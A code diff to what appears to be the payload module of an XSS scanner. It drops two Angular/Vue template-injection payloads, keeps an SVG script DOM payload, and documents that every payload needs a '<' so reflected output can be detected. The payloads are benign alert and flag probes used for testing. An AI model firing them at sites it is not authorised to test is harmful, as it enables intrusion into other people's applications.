@@ -1,5 +1,8 @@
 """
-xss_payloads.py – classic, modern template‑inject, WAF bypass, Base64 iframe.
+xss_payloads.py – classic, WAF bypass, Base64 iframe, DOM flag payloads.
+
+Every payload must contain '<': the reflected check relies on that to tell a
+raw reflection from an HTML-escaped one.
 """
 import socket
 from utils import b64_iframe
@@ -31,13 +34,7 @@ DOM = [
     '<svg><script>window.__domxss=1</script></svg>',
 ]
 
-# Modern template‑injection (Angular / Vue / React SSR)
-TEMPLATE = [
-    '{{constructor.constructor("alert(1)")()}}',
-    '{{__proto__.constructor.constructor("alert(1)")()}}',
-]
-
-ALL = REFLECTIVE + DOM + TEMPLATE
+ALL = REFLECTIVE + DOM
 
 def all_payloads(include_waf: bool) -> list[str]:
     return ALL + (WAF_BYPASS if include_waf else [])
